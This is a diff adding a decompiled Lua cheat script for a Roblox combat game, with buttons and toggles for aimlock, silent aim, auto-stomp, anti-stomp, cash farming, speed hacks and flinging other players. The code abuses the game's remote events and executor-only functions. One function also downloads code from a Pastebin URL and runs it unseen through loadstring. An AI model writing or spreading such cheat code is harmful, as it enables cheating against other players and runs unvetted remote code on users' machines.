+    _TextButton.Draggable = true
+    _TextButton.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton.BackgroundTransparency = 0
+    _TextButton.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton.Position = _new2(0.8, 0, 0, 0)
+    _TextButton.Size = _new2(0, 60, 0, 36)
+    _TextButton.Font = Enum.Font.GothamSemibold
+    _TextButton.Text = 'RightClick'
+    _TextButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton.TextSize = 12
+
+    _TextButton.MouseButton1Click:Connect(function()
+        task.wait(0.6)
+        mouse2press()
+    end)
+end
+local function v309()
+    local _ScreenGui3 = _new('ScreenGui')
+    local _TextButton2 = _new('TextButton')
+    local _TextButton3 = _new('TextButton')
+    local u308 = u301()
+
+    _ScreenGui3.Parent = game.CoreGui
+    _ScreenGui3.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    _TextButton2.Name = 'MACRO'
+    _TextButton2.Parent = _ScreenGui3
+    _TextButton2.Draggable = true
+    _TextButton2.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton2.BackgroundTransparency = 0
+    _TextButton2.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton2.Position = _new2(0.8, 0, 0, 0)
+    _TextButton2.Size = _new2(0, 60, 0, 36)
+    _TextButton2.Font = Enum.Font.GothamSemibold
+    _TextButton2.Text = 'Macro'
+    _TextButton2.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton2.TextSize = 12
+
+    function Spam()
+        u308 = u301()
+
+        if _TextButton2.Text == 'Macro: Enabled' and _LocalPlayer.Character then
+            firesignal(u308.Activated)
+        end
+    end
+
+    _TextButton2.MouseButton1Down:Connect(function()
+        if _TextButton2.Text ~= 'Macro' then
+            _TextButton2.Text = 'Macro'
+        else
+            _TextButton2.Text = 'Macro: Enabled'
+        end
+    end)
+
+    _TextButton3.Name = 'Settings'
+    _TextButton3.Parent = _ScreenGui3
+    _TextButton3.Draggable = true
+    _TextButton3.BackgroundColor3 = Color3.fromRGB(116, 116, 116)
+    _TextButton3.BackgroundTransparency = 0
+    _TextButton3.BorderColor3 = Color3.fromRGB(62, 62, 62)
+    _TextButton3.Position = _new2(0.6, 0, 0, 0)
+    _TextButton3.Size = _new2(0, 60, 0, 36)
+    _TextButton3.Font = Enum.Font.GothamSemibold
+    _TextButton3.Text = 'Fast'
+    _TextButton3.TextColor3 = Color3.fromRGB(255, 255, 255)
+    _TextButton3.TextSize = 12
+
+    _TextButton3.MouseButton1Down:Connect(function()
+        if _TextButton3.Text ~= 'Normal' then
+            if _TextButton3.Text ~= 'Fast' then
+                if _TextButton3.Text == 'Slow' then
+                    _TextButton3.Text = 'Normal'
+                end
+            else
+                _TextButton3.Text = 'Slow'
+            end
+        else
+            _TextButton3.Text = 'Fast'
+        end
+    end)
+    _RunService.RenderStepped:connect(function()
+        if _TextButton3.Text == 'Fast' then
+            Spam()
+        end
+    end)
+    _Heartbeat:connect(function()
+        if _TextButton3.Text == 'Normal' then
+            Spam()
+        end
+    end)
+    _RunService.Stepped:connect(function()
+        if _TextButton3.Text == 'Slow' then
+            Spam()
+        end
+    end)
+end
+local function u311(p310)
+    if _LocalPlayer.Character then
+        _FireServer(_MainEvent, 'DropMoney', p310)
+    end
+end
+local function v313(p312)
+    u233.AutoDrop = p312
+
+    while u233.AutoDrop do
+        u311(u233.Money)
+        _Heartbeat:Wait()
+    end
+end
+local function v319(p314)
+    u233.CashAura = p314
+
+    while u233.CashAura do
+        local v315 = next
+        local v316, v317 = _GetChildren(workspace.Ignored.Drop)
+
+        while true do
+            local v318
+
+            v317, v318 = v315(v316, v317)
+
+            if v317 == nil then
+                break
+            end
+            if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (_IsA(v318, 'Part') and (v318.Name == 'MoneyDrop' and (v318.Position - _WaitForChild(_LocalPlayer.Character, 'HumanoidRootPart').Position).Magnitude <= 13)))) then
+                fireclickdetector(_FindFirstChild(v318, 'ClickDetector'))
+            end
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function u320()
+    if _LocalPlayer.Character and _FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') then
+        _LocalPlayer.Character.HumanoidRootPart.CFrame = _new3(0, workspace.FallenPartsDestroyHeight + 5, 0)
+    end
+end
+local function v322(p321)
+    u233.AutoStomp = p321
+
+    while u233.AutoStomp do
+        task.wait()
+
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _FireServer(_MainEvent, 'Stomp')
+        end
+    end
+end
+local function v324(p323)
+    u233.AntiBag = p323
+
+    while u233.AntiBag do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and _FindFirstChild(_LocalPlayer.Character, 'Christmas_Sock')))) then
+            _Destroy(_LocalPlayer.Character.Christmas_Sock)
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+
+local u325 = {
+    'NoJumping',
+    'ReduceWalk',
+    'NoWalkSpeed',
+}
+
+local function v331(p326)
+    u233.AntiSlow = p326
+
+    while u233.AntiSlow do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and _FindFirstChild(_LocalPlayer.Character.BodyEffects, 'Movement')))) then
+            local v327 = next
+            local v328 = u325
+            local v329 = nil
+
+            while true do
+                local v330
+
+                v329, v330 = v327(v328, v329)
+
+                if v329 == nil then
+                    break
+                end
+                if _FindFirstChild(_LocalPlayer.Character.BodyEffects.Movement, v330) then
+                    _Destroy(_LocalPlayer.Character.BodyEffects.Movement[v330])
+                end
+            end
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v333(p332)
+    u233.InvisibleBombox = p332
+
+    while u233.InvisibleBombox do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and (_FindFirstChild(_LocalPlayer.Character, 'BOOMBOXHANDLE') and not _FindFirstChild(_LocalPlayer.Character.BOOMBOXHANDLE, 'Mesh'))))) then
+            _Destroy(_LocalPlayer.Character.BOOMBOXHANDLE.Mesh)
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v344(p334)
+    u233.MoneyEsp = p334
+
+    if u233.MoneyEsp then
+        function loop()
+            local v335 = next
+            local v336, v337 = _GetDescendants(workspace.Ignored.Drop)
+
+            while true do
+                local v338
+
+                v337, v338 = v335(v336, v337)
+
+                if v337 == nil then
+                    break
+                end
+                if _IsA(v338, 'BillboardGui') then
+                    v338.AlwaysOnTop = true
+                    v338.Size = _new2(0, 25, 0, 50)
+                end
+            end
+        end
+
+        local v339 = _Heartbeat
+
+        u233.Connections.MoneyEsp = v339:connect(loop)
+    elseif u233.Connections.MoneyEsp then
+        u233.Connections.MoneyEsp:Disconnect()
+
+        u233.Connections.MoneyEsp = nil
+
+        local v340 = next
+        local v341, v342 = _GetDescendants(workspace.Ignored.Drop)
+
+        while true do
+            local v343
+
+            v342, v343 = v340(v341, v342)
+
+            if v342 == nil then
+                break
+            end
+            if _IsA(v343, 'BillboardGui') then
+                v343.AlwaysOnTop = false
+                v343.Size = _new2(2, 0, 0, 3)
+            end
+        end
+    end
+end
+local function u347(p345)
+    u233.AntiStomp = p345
+
+    if u233.AntiStomp then
+        function loop()
+            if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and _LocalPlayer.Character.Humanoid.Health <= 45) then
+                _LocalPlayer.Character.BodyEffects['K.O'].Value = false
+
+                u320()
+            end
+        end
+
+        local v346 = _Heartbeat
+
+        u233.Connections.AntiStomp = v346:connect(loop)
+    elseif u233.Connections.AntiStomp then
+        u233.Connections.AntiStomp:Disconnect()
+
+        u233.Connections.AntiStomp = nil
+    end
+end
+local function v354(p348)
+    u233.AutoBlock = p348
+
+    if u233.AutoBlock then
+        function loop()
+            local v349 = next
+            local v350, v351 = _GetChildren(_Players)
+
+            while true do
+                local v352
+
+                v351, v352 = v349(v350, v351)
+
+                if v351 == nil then
+                    break
+                end
+                if v352 ~= _LocalPlayer and (_LocalPlayer.Character and (_WaitForChild(v352.Character, 'HumanoidRootPart').Position - _WaitForChild(_LocalPlayer.Character, 'HumanoidRootPar').Position).Magnitude <= 18) then
+                    if v352.Character.BodyEffects.Attacking.Value and _FindFirstChild(v352.Character.BodyEffects.Movement, 'ReduceWalk') then
+                        _FireServer(_MainEvent, 'Block', true)
+                    else
+                        _FireServer(_MainEvent, 'Block', false)
+                    end
+                end
+            end
+        end
+
+        local v353 = _Heartbeat
+
+        u233.Connections.AutoBlock = v353:connect(loop)
+    elseif u233.Connections.AutoBlock then
+        u233.Connections.AutoBlock:Disconnect()
+
+        u233.Connections.AutoBlock = nil
+    end
+end
+local function v359()
+    _Heartbeat:Connect(function()
+        local v355 = next
+        local v356, v357 = _GetDescendants(_LocalPlayer.Character)
+
+        while true do
+            local v358
+
+            v357, v358 = v355(v356, v357)
+
+            if v357 == nil then
+                break
+            end
+            if _LocalPlayer.Character and (_IsA(v358, 'Sound') and (v358.Name == 'Swimming' and v358.Playing == true)) then
+                v358.Playing = false
+            end
+        end
+    end)
+    loadstring(game:HttpGet('https://pastebin.com/raw/sa3QetGE'))()
+end
+local function v364()
+    local v360 = next
+    local v361, v362 = _GetDescendants(workspace)
+
+    while true do
+        local v363
+
+        v362, v363 = v360(v361, v362)
+
+        if v362 == nil then
+            break
+        end
+        if _LocalPlayer.Character and _IsA(v363, 'Tool') then
+            v363.Handle.CFrame = _LocalPlayer.Character.HumanoidRootPart.CFrame
+        end
+    end
+end
+local function v366(p365)
+    u233.Speed = p365
+
+    if u233.Speed and (_LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and (_WaitForChild(_LocalPlayer.Character.BodyEffects, 'Movement') and not _FindFirstChild(_LocalPlayer.Character.BodyEffects.Movement, 'SuperSpeed')))))) then
+        _new('Folder', _LocalPlayer.Character.BodyEffects.Movement).Name = 'SuperSpeed'
+    else
+        _Destroy(_LocalPlayer.Character.BodyEffects.Movement.SuperSpeed)
+    end
+end
+local function v368(p367)
+    u233.SuperJump = p367
+
+    if u233.SuperJump and (_LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and (_WaitForChild(_LocalPlayer.Character, 'BodyEffects') and (_WaitForChild(_LocalPlayer.Character.BodyEffects, 'Movement') and not _FindFirstChild(_LocalPlayer.Character.BodyEffects.Movement, 'HulkJump'))))))) then
+        _new('Folder', _LocalPlayer.Character.BodyEffects.Movement).Name = 'HulkJump'
+    else
+        _Destroy(_LocalPlayer.Character.BodyEffects.Movement.HulkJump)
+    end
+end
+local function v370(p369)
+    u233.AutoReload = p369
+
+    while u233.AutoReload do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) and (_LocalPlayer.Character:FindFirstChildWhichIsA('Tool') and _WaitForChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool'), 'Ammo').Value == 0) then
+            _FireServer(_MainEvent, 'Reload', _LocalPlayer.Character:FindFirstChildWhichIsA('Tool'))
+        end
+
+        _Heartbeat:wait()
+    end
+end
+local function v372(p371)
+    u233.AutoMask = p371
+
+    while u233.AutoMask do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and (not _LocalPlayer.Character.BodyEffects['K.O'].Value and (not _FindFirstChild(_LocalPlayer.Character, 'In-gameMask') and u288('Surgeon Mask', '26'))))) then
+            u266('[Mask]')
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v374(p373)
+    u233.InvisibleMask = p373
+
+    while u233.InvisibleMask do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'In-gameMask') and _FindFirstChild(_LocalPlayer.Character['In-gameMask'], 'Handle')) then
+            _Destroy(_LocalPlayer.Character['In-gameMask'].Handle)
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v384(p375)
+    u233.SeeMaskedPlayers = p375
+
+    while u233.SeeMaskedPlayers do
+        local v376 = next
+        local v377, v378 = _GetChildren(_Players)
+
+        while true do
+            local v379
+
+            v378, v379 = v376(v377, v378)
+
+            if v378 == nil then
+                break
+            end
+            if v379.Character and (_FindFirstChild(v379.Character, 'Humanoid') and _FindFirstChild(v379.Character, 'In-gameMask')) then
+                v379.Character.Humanoid.DisplayDistanceType = 'Viewer'
+            end
+        end
+
+        _Heartbeat:Wait()
+    end
+
+    local v380 = next
+    local v381, v382 = _GetChildren(_Players)
+
+    while true do
+        local v383
+
+        v382, v383 = v380(v381, v382)
+
+        if v382 == nil then
+            break
+        end
+        if v383.Character and (_FindFirstChild(v383.Character, 'Humanoid') and _FindFirstChild(v383.Character, 'In-gameMask')) then
+            v383.Character.Humanoid.DisplayDistanceType = 'None'
+        end
+    end
+end
+local function v385()
+    if _LocalPlayer.Character and (_WaitForChild(_LocalPlayer.Character, 'BodyEffects') and (_WaitForChild(_LocalPlayer.Character.BodyEffects, 'Grabbed') and _LocalPlayer.Character.BodyEffects.Grabbed.Value ~= nil)) then
+        _LocalPlayer.Character.BodyEffects.Grabbed:Remove()
+    else
+        Notification('Grab someone and retry again')
+    end
+end
+local function v388(p386)
+    u233.touchfling = p386
+
+    while u233.touchfling do
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value))) then
+            local _Velocity = _LocalPlayer.Character.HumanoidRootPart.Velocity
+
+            _LocalPlayer.Character.HumanoidRootPart.AssemblyLinearVelocity = _new5(_random(50000), _random(50000), _random(50000))
+
+            _RunService.RenderStepped:Wait()
+
+            _LocalPlayer.Character.HumanoidRootPart.Velocity = _Velocity
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v390(p389)
+    u233.Fakelag = p389
+
+    while u233.Fakelag do
+        wait()
+
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'HumanoidRootPart') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value))) then
+            _LocalPlayer.Character.HumanoidRootPart.Anchored = true
+
+            wait(0.2)
+
+            _LocalPlayer.Character.HumanoidRootPart.Anchored = false
+        end
+    end
+end
+local function v391()
+    if _LocalPlayer.Character and _FindFirstChild(_LocalPlayer, 'PlayerGui') then
+        _LocalPlayer.PlayerGui.Chat.Frame.ChatChannelParentFrame.Visible = true
+        _LocalPlayer.PlayerGui.Chat.Frame.ChatChannelParentFrame.Position = _new2(0, 0, -0.008, 0)
+        _LocalPlayer.PlayerGui.Chat.Frame.ChatChannelParentFrame.Size = _new2(1, 0, 1, 0)
+        _LocalPlayer.PlayerGui.Chat.Frame.ChatBarParentFrame.Position = _LocalPlayer.PlayerGui.Chat.Frame.ChatChannelParentFrame.Position + _new2(UDim.new(), _LocalPlayer.PlayerGui.Chat.Frame.ChatChannelParentFrame.Size.Y)
+    end
+end
+local function v394(p392)
+    u233.Invisiblegun = p392
+
+    if u233.Invisiblegun then
+        local v393 = _Heartbeat
+
+        u233.Connections.Invisiblegun = v393:connect(function()
+            if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) and (_LocalPlayer.Character:FindFirstChildWhichIsA('Tool') and (_FindFirstChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool'), 'Handle') and _FindFirstChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle, 'WeldConstraint'))) then
+                _Destroy(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle.WeldConstraint)
+            end
+        end)
+    else
+        u233.Connections.Invisiblegun:Disconnect()
+
+        u233.Connections.Invisiblegun = nil
+    end
+end
+local function v395()
+    if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) and (_LocalPlayer.Character:FindFirstChildWhichIsA('Tool') and (_FindFirstChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool'), 'Handle') and _FindFirstChild(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle, 'ShootBBGUI'))) then
+        _Destroy(_LocalPlayer.Character:FindFirstChildWhichIsA('Tool').Handle.ShootBBGUI)
+    end
+end
+local function v401(p396)
+    u233.stopmusic = p396
+
+    while u233.stopmusic do
+        local v397 = next
+        local v398, v399 = _GetDescendants(workspace.Players)
+
+        while true do
+            local v400
+
+            v399, v400 = v397(v398, v399)
+
+            if v399 == nil then
+                break
+            end
+            if _IsA(v400, 'Sound') and (v400.Name == 'BOOMBOXSOUND' and v400.Playing == true) then
+                v400.Playing = false
+            end
+        end
+
+        _Heartbeat:Wait()
+    end
+end
+local function v402()
+    if _FindFirstChild(_LocalPlayer.Backpack, 'Speed') then
+        Notification('You Already Own Speed Tool!')
+    else
+        tool = _new('Tool')
+        tool.RequiresHandle = false
+        tool.Name = 'Speed'
+
+        tool.Equipped:connect(function()
+            _LocalPlayer.Character.Humanoid.Name = 'Humz'
+            _LocalPlayer.Character.Humz.WalkSpeed = 400
+        end)
+        tool.Unequipped:connect(function()
+            _LocalPlayer.Character.Humz.Name = 'Humanoid'
+        end)
+
+        tool.Parent = _LocalPlayer.Backpack
+
+        _LocalPlayer.CharacterAdded:connect(function()
+            tool.Parent = _LocalPlayer.Backpack
+        end)
+    end
+end
+local function u406(p403)
+    local v404 = _max(p403 or 0, 0.001)
+    local v405 = 0
+
+    while v405 < v404 do
+        v405 = v405 + _Heartbeat:Wait()
+    end
+
+    return v405
+end
+local function u419()
+    local _huge2 = math.huge
+    local v408 = next
+    local v409, v410 = _Players:GetPlayers()
+    local v411 = nil
+
+    while true do
+        local v412
+
+        v410, v412 = v408(v409, v410)
+
+        if v410 == nil then
+            break
+        end
+        if v412 ~= _LocalPlayer and v412.Character and (v412.Character:FindFirstChild(u233.AimPart) and (not v412.Character:FindFirstChild('GRABBING_CONSTRAINT') and (v412.Character:FindFirstChild('BodyEffects') and (v412.Character.BodyEffects:FindFirstChild('K.O') and not v412.Character.BodyEffects['K.O'].Value)))) then
+            local _Position2 = workspace.CurrentCamera.CFrame.Position
+            local v414 = workspace:Raycast(_Position2, (v412.Character[u233.AimPart].Position - _Position2).Unit * 1000, u32)
+
+            if v414 and v414.Instance and v414.Instance:IsDescendantOf(v412.Character) then
+                local v415, v416 = workspace.CurrentCamera:WorldToViewportPoint(v412.Character[u233.AimPart].Position)
+
+                if v416 then
+                    local v417 = _UserInputService
+                    local _Magnitude = (_new4(v415.X, v415.Y) - v417:GetMouseLocation()).Magnitude
+
+                    if _Magnitude < _huge2 and _Magnitude <= 150 then
+                        Pos = nil
+                        v411 = v412
+                        _huge2 = _Magnitude
+                    end
+                end
+            end
+        end
+    end
+
+    return v411
+end
+
+local _Tool = _new('Tool')
+local _SelectionBox = _new('SelectionBox')
+
+local function v426(p422)
+    u233.Aimlock = p422
+
+    if u233.Aimlock then
+        _Tool.Name = 'Aimlock'
+        _Tool.Parent = _LocalPlayer.Backpack
+        _Tool.RequiresHandle = false
+        _Tool.TextureId = 'rbxassetid://5998624778'
+        _SelectionBox.LineThickness = 0.5
+        _SelectionBox.Parent = _CoreGui
+
+        _Tool.Activated:Connect(function()
+            local v423 = u419()
+
+            if v423 then
+                u233.locked = v423
+            else
+                _SelectionBox.Adornee = nil
+                u233.locked = nil
+            end
+        end)
+        _LocalPlayer.CharacterAdded:Connect(function(p424)
+            if u233.Aimlock then
+                _Tool.Parent = _LocalPlayer.Backpack
+                u32.FilterDescendantsInstances = {p424, _Ignored}
+            end
+        end)
+
+        local _Aimlock = u273('Aimlock')
+
+        _Heartbeat:Connect(function()
+            _Aimlock = u273('Aimlock')
+
+            if u233.locked and (u233.locked.Character and (_FindFirstChild(u233.locked.Character, 'HumanoidRootPart') and _FindFirstChild(u233.locked.Character, u233.AimPart))) then
+                _SelectionBox.Adornee = u233.locked.Character.HumanoidRootPart
+            end
+            if u233.Aimlock then
+                if not _Aimlock then
+                    _Tool.Parent = _LocalPlayer.Backpack
+                end
+            else
+                _SelectionBox.Adornee = nil
+                _Tool.Parent = nil
+            end
+        end)
+    else
+        u233.locked = nil
+    end
+end
+
+local _Tool2 = _new('Tool')
+local _SelectionBox2 = _new('SelectionBox')
+
+local function v433(p429)
+    u233.Camlock = p429
+
+    if u233.Camlock then
+        _Tool2.Name = 'Camlock'
+        _Tool2.Parent = _LocalPlayer.Backpack
+        _Tool2.RequiresHandle = false
+        _SelectionBox2.LineThickness = 0.5
+        _SelectionBox2.Parent = _CoreGui
+
+        _Tool2.Activated:Connect(function()
+            local v430 = u419()
+
+            if v430 then
+                u233.locked = v430
+            else
+                _SelectionBox2.Adornee = nil
+                u233.locked = nil
+            end
+        end)
+        _LocalPlayer.CharacterAdded:Connect(function(p431)
+            if u233.Camlock then
+                _Tool2.Parent = _LocalPlayer.Backpack
+                u32.FilterDescendantsInstances = {p431, _Ignored}
+            end
+        end)
+
+        local _Camlock = u273('Camlock')
+
+        _RunService.RenderStepped:Connect(function()
+            _Camlock = u273('Camlock')
+
+            if u233.Camlock and (u233.locked and (u233.locked.Character and (_FindFirstChild(u233.locked.Character, 'HumanoidRootPart') and _FindFirstChild(u233.locked.Character, u233.AimPart)))) then
+                _CurrentCamera.CFrame = _new3(_CurrentCamera.CFrame.Position, u224(u233.locked.Character[u233.AimPart]).Position)
+                _SelectionBox2.Adornee = u233.locked.Character.HumanoidRootPart
+            end
+            if u233.Camlock then
+                if not _Camlock then
+                    _Tool2.Parent = _LocalPlayer.Backpack
+                end
+            else
+                _SelectionBox2.Adornee = nil
+                _Tool2.Parent = nil
+            end
+        end)
+    else
+        u233.locked = nil
+    end
+end
+
+u233.Drawings.AimbotCircle.Color = Color3.new(1, 0, 0)
+u233.Drawings.AimbotCircle.Radius = 150
+u233.Drawings.AimbotCircle.Thickness = 1
+u233.Drawings.AimbotLine.Color = Color3.new(1, 1, 1)
+u233.Drawings.SilentAimDot.Color = Color3.new(1, 0, 0)
+u233.Drawings.SilentAimDot.Radius = 3
+u233.Drawings.SilentAimDot.Filled = true
+
+local function u445()
+    local _huge3 = math.huge
+    local v435 = next
+    local v436, v437 = _GetChildren(_Players)
+    local v438 = nil
+    local v439 = nil
+
+    while true do
+        local v440
+
+        v437, v440 = v435(v436, v437)
+
+        if v437 == nil then
+            break
+        end
+        if v440 ~= _LocalPlayer and (v440.Character and (_FindFirstChild(v440.Character, u233.AimPart) and (not _FindFirstChild(v440.Character, 'GRABBING_CONSTRAINT') and (_FindFirstChild(v440.Character, 'BodyEffects') and (_FindFirstChild(v440.Character.BodyEffects, 'K.O') and not v440.Character.BodyEffects['K.O'].Value))))) then
+            local v441 = workspace:Raycast(_CurrentCamera.CFrame.Position, (v440.Character[u233.AimPart].Position - _CurrentCamera.CFrame.Position).Unit * 1000, u32)
+
+            if v441 and (v441.Instance and _IsDescendantOf(v441.Instance, v440.Character)) then
+                local v442, v443 = _CurrentCamera:WorldToViewportPoint(v440.Character[u233.AimPart].Position)
+
+                if v443 then
+                    local _Magnitude2 = (_new4(v442.X, v442.Y) - u22).Magnitude
+
+                    if _Magnitude2 < _huge3 then
+                        if _Magnitude2 <= 150 then
+                            v439 = v442
+                            v438 = v440
+                            _huge3 = _Magnitude2
+                        end
+                    end
+                end
+            end
+        end
+    end
+
+    return v438, v439
+end
+
+u233.Drawings.AimbotCircle.Visible = false
+
+local function v454(p446)
+    u233.SilentAim = p446
+    u233.Drawings.AimbotLine.Visible = false
+    u233.Drawings.SilentAimDot.Visible = false
+
+    if u233.SilentAim then
+        u233.Drawings.AimbotCircle.Visible = true
+
+        local function v452()
+            u22 = _CurrentCamera.ViewportSize * 0.5
+
+            local v447, v448 = u445()
+
+            u233.locked = v447
+            u233.Drawings.AimbotLine.Visible = v447 ~= nil
+            u233.Drawings.SilentAimDot.Visible = false
+
+            if v447 then
+                local v449 = v447.Character[u233.AimPart]
+                local v450, v451 = workspace.CurrentCamera:WorldToViewportPoint(u224(v449).Position)
+
+                if v451 then
+                    u233.Drawings.SilentAimDot.Visible = true
+                    u233.Drawings.SilentAimDot.Position = _new4(v450.X, v450.Y)
+                end
+
+                u233.Drawings.AimbotLine.From = u22
+                u233.Drawings.AimbotLine.To = _new4(v448.X, v448.Y)
+            end
+
+            u233.Drawings.AimbotCircle.Position = u22
+        end
+
+        local v453 = _Heartbeat
+
+        u233.Connections.SilentAim = v453:Connect(v452)
+    else
+        u233.Drawings.AimbotCircle.Visible = false
+        u233.Drawings.AimbotLine.Visible = false
+        u233.Drawings.SilentAimDot.Visible = false
+
+        if u233.Connections.SilentAim then
+            u233.Connections.SilentAim:Disconnect()
+
+            u233.Connections.SilentAim = nil
+        end
+    end
+end
+local function v456(p455)
+    u233.AutoPrediction1 = p455
+
+    if u233.AutoPrediction1 then
+        u233.Connections.AutoPrediction = _RunService.RenderStepped:connect(function()
+            u233.Prediction = _min(0.2077 + 0.00056 * _DataPing:GetValue(), 1)
+        end)
+    else
+        u233.Prediction = 0
+
+        u233.Connections.AutoPrediction:Disconnect()
+
+        u233.Connections.AutoPrediction = nil
+    end
+end
+local function v458(p457)
+    u233.AutoPrediction2 = p457
+
+    if u233.AutoPrediction2 then
+        u233.Connections.AutoPrediction = _RunService.RenderStepped:connect(function()
+            u233.Prediction = _min(0.2077 + 0.00057 * _DataPing:GetValue(), 1)
+        end)
+    else
+        u233.Prediction = 0
+
+        u233.Connections.AutoPrediction:Disconnect()
+
+        u233.Connections.AutoPrediction = nil
+    end
+end
+local function v460(p459)
+    u233.AutoPrediction3 = p459
+
+    if u233.AutoPrediction3 then
+        u233.Connections.AutoPrediction = _RunService.RenderStepped:connect(function()
+            u233.Prediction = _min(0.2077 + 0.00058 * _DataPing:GetValue(), 1)
+        end)
+    else
+        u233.Prediction = 0
+
+        u233.Connections.AutoPrediction:Disconnect()
+
+        u233.Connections.AutoPrediction = nil
+    end
+end
+local function v462(p461)
+    u233.AutoPrediction4 = p461
+
+    if u233.AutoPrediction4 then
+        u233.Connections.AutoPrediction = _RunService.RenderStepped:connect(function()
+            u233.Prediction = _min(0.2077 + 0.00059 * _DataPing:GetValue(), 1)
+        end)
+    else
+        u233.Prediction = 0
+
+        u233.Connections.AutoPrediction:Disconnect()
+
+        u233.Connections.AutoPrediction = nil
+    end
+end
+local function v464(p463)
+    u233.FOV = p463
+
+    _Heartbeat:connect(function()
+        if u233.FOV and u233.SilentAim then
+            u233.Drawings.AimbotCircle.Visible = false
+        elseif not u233.FOV and u233.SilentAim then
+            u233.Drawings.AimbotCircle.Visible = true
+        end
+    end)
+end
+local function u469()
+    local v465 = next
+    local v466, v467 = _GetChildren(workspace.Cashiers)
+
+    while true do
+        local v468
+
+        v467, v468 = v465(v466, v467)
+
+        if v467 == nil then
+            break
+        end
+        if _FindFirstChild(v468, 'Head') and (_FindFirstChild(v468, 'Humanoid') and v468.Humanoid.Health > 0) then
+            return v468
+        end
+    end
+end
+local function u474()
+    local v470 = next
+    local v471, v472 = _GetDescendants(workspace)
+
+    while true do
+        local v473
+
+        v472, v473 = v470(v471, v472)
+
+        if v472 == nil then
+            break
+        end
+        if _IsA(v473, 'Seat') then
+            _Destroy(v473)
+        end
+    end
+end
+local function v489(p475)
+    u233.Autofarm = p475
+
+    while u233.Autofarm do
+        task.wait()
+
+        if _LocalPlayer.Character and (_FindFirstChild(_LocalPlayer.Character, 'Humanoid') and (_FindFirstChild(_LocalPlayer.Character, 'FULLY_LOADED_CHAR') and not _LocalPlayer.Character.BodyEffects['K.O'].Value)) then
+            _RunService.RenderStepped:connect(function()
+                if u233.Autofarm then
+                    local v476, v477, v478 = pairs(_GetChildren(game:GetService('Workspace').Ignored.Drop))
+
+                    while true do
+                        local v479
+
+                        v478, v479 = v476(v477, v478)
+
+                        if v478 == nil then
+                            break
+                        end
